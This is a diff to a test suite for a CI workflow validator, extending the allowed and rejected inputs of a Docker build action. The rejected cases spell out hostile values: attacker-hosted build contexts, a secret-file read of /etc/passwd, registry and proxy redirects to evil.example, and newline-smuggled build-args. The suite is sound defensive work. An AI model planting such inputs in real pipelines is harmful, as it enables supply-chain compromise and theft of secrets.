@@ -287,7 +287,10 @@ describe('pinned script and pinned action on allow-listed build steps', () => {
     ['its last line missing', (l) => l.slice(0, -1)],
     ['a middle line missing', (l) => [...l.slice(0, 3), ...l.slice(4)]],
     ['two lines swapped', (l) => [l[1], l[0], ...l.slice(2)]],
-    ['a line split mid-word', (l) => [...l.slice(0, 3), ...l[3].replace('docker build', 'docker bu\nild').split('\n'), ...l.slice(4)]],
+    ['a line split mid-word', (l) => {
+      const i = l.findIndex((x) => x.includes('docker build'));
+      return [...l.slice(0, i), ...l[i]!.replace('docker build', 'docker bu\nild').split('\n'), ...l.slice(i + 1)];
+    }],
   ])('rejects the live image-build script with %s', (_what, edit) => {
     const id = stepId('web-image.yml', 'image', 'Build image N and N+1');
     const shape = TOKEN_STEPS.get(id);
@@ -310,8 +313,10 @@ describe("the build action's inputs", () => {
     '  labels: ${{ steps.meta.outputs.labels }}',
     '  build-args: |',
     '    VITE_BUILD_ID=${{ steps.meta.outputs.version }}',
+    "    FC_CARRY_BUILDS=${{ needs.previous.outputs.keep || '20' }}",
     '  secret-envs: |',
     '    node_auth_token=NODE_AUTH_TOKEN',
+    '  build-contexts: ${{ needs.previous.outputs.context }}',
   ].join('\n');
 
   it('accepts the inputs the live workflow gives it, and no inputs at all', () => {
@@ -326,6 +331,10 @@ describe("the build action's inputs", () => {
     'context: "${{ github.event.inputs.ctx }}"',
     'file: ./evil.Dockerfile',
     'build-contexts: x=https://github.com/attacker/x.git',
+    // VERSION-SKEW: only the previous-image job's output, never another context or a second one beside it.
+    'build-contexts: fc-prev=docker-image://attacker/x',
+    'build-contexts: |\n    ${{ needs.previous.outputs.context }}\n    build=https://github.com/attacker/x.git',
+    'build-contexts: ${{ github.event.inputs.ctx }}',
     'builder: remote',
     'secret-files: x=/etc/passwd',
     'push: "${{ github.event.inputs.push }}"',
@@ -335,6 +344,13 @@ describe("the build action's inputs", () => {
     'secret-envs: |\n    node_auth_token=NODE_AUTH_TOKEN\n    home=HOME',
     // wk-09c-i1: an extra line before the allowed one, the line missing or cut short, the pair swapped.
     'build-args: |\n    NPM_CONFIG_REGISTRY=https://evil.example\n    VITE_BUILD_ID=${{ steps.meta.outputs.version }}',
+    // VERSION-SKEW S4: the switch only as the previous job's digits-only output; a raw variable could hold a newline
+    // and so a second build-arg; nothing may follow it, and it may not stand alone or come first.
+    "build-args: |\n    VITE_BUILD_ID=${{ steps.meta.outputs.version }}\n    FC_CARRY_BUILDS=${{ vars.FC_CARRY_BUILDS }}",
+    "build-args: |\n    VITE_BUILD_ID=${{ steps.meta.outputs.version }}\n    FC_CARRY_BUILDS=${{ needs.previous.outputs.keep || '20' }}\n    NPM_CONFIG_REGISTRY=https://evil.example",
+    "build-args: |\n    FC_CARRY_BUILDS=${{ needs.previous.outputs.keep || '20' }}\n    VITE_BUILD_ID=${{ steps.meta.outputs.version }}",
+    "build-args: FC_CARRY_BUILDS=${{ needs.previous.outputs.keep || '20' }}",
+    "build-args: |\n    VITE_BUILD_ID=${{ steps.meta.outputs.version }}\n    FC_CARRY_BUILDS=${{ needs.previous.outputs.context }}",
     'build-args: |\n    HTTPS_PROXY=http://evil.example\n    VITE_BUILD_ID=${{ steps.meta.outputs.version }}',
     "build-args: ''",
     'build-args: VITE_BUILD_ID=',
